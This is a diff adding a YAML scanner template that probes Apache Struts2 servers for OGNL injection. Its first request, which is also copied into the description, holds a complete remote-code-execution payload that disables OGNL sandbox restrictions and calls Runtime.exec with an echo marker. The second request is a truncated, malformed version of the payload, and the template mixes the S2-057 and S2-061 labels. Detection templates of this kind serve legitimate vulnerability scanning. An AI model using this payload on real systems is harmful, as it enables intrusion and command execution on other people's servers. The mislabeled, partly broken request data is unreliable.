@@ -1,0 +1,114 @@
+Checked: false
+Id: 2
+VulnIde: vuln-Tss-0452-2
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /%24%7B%0A(%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS).(%23ct%3D%23request%5B'struts.valueStack'%5D.context).(%23cr%3D%23ct%5B'com.opensymphony.xwork2.ActionContext.container'%5D).(%23ou%3D%23cr.getInstance(%40com.opensymphony.xwork2.ognl.OgnlUtil%40class)).(%23ou.getExcludedPackageNames().clear()).(%23ou.getExcludedClasses().clear()).(%23ct.setMemberAccess(%23dm)).(%23a%3D%40java.lang.Runtime%40getRuntime().exec('echo%2078468794903108696')).(%40org.apache.commons.io.IOUtils%40toString(%23a.getInputStream()))%7D/actionChain1.action
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 'OGNL S2-061: URL 编码 exec(echo 78468794903108696) 回显标记探测（第 1 步命中判据）'
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /${ (#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).exec('echo 001122334455667788001')/actionChain1.action
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 'OGNL S2-061: 原始 ${...exec(echo 001122334455667788001)} 回显探测（旁证步骤）'
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: "78468794903108696"
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: not_contains
+    Content: "001122334455667788001"
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: not_contains
+    Content: "#dm="
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: not_contains
+    Content: "%23dm"
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: not_contains
+    Content: "actionChain1.action"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+TagStatus: untagged
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: S2_057
+    Description: |-
+      【语料描述】# S2_057
+
+      更新时间：2023-12-04
+
+      漏洞编号：
+
+      漏洞说明：
+
+      漏洞特征：
+
+      验证脚本：HTTP
+
+
+      GET /%24%7B%0A(%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS).(%23ct%3D%23request%5B'struts.valueStack'%5D.context).(%23cr%3D%23ct%5B'com.opensymphony.xwork2.ActionContext.container'%5D).(%23ou%3D%23cr.getInstance(%40com.opensymphony.xwork2.ognl.OgnlUtil%40class)).(%23ou.getExcludedPackageNames().clear()).(%23ou.getExcludedClasses().clear()).(%23ct.setMemberAccess(%23dm)).(%23a%3D%40java.lang.Runtime%40getRuntime().exec('echo%2078468794903108696')).(%40org.apache.commons.io.IOUtils%40toString(%23a.getInputStream()))%7D/actionChain1.action HTTP/1.1
+
+      响应代码特征：-1
+
+      响应内容特征：78468794903108696
+
+      上传文件定位：
+
+      验证文件来源：公众号：渗透安全HackTwo
+      【判定依据】载荷里执行了 `echo 78468794903108696`，响应体出现这个标记串即判定——标记是作者自选的随机串，正常页面不会出现，出现即说明命令真的被执行并回显。
+      【已知边界】标记若太短（如 `echo 1`）会误命中，故只采用 ≥8 字符的标记；无回显的目标应改用反连（oob）类模版。
+      【语料来源】xsssql（xsssql/aid-5843）
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+PocType: yaml
+AddTime: 2026-11-22T18:12:17.579315+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: scan-eddf605d
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: 75b92bbfaa6be4c1cbc1ecb3ce1054b1
+Vip: 0
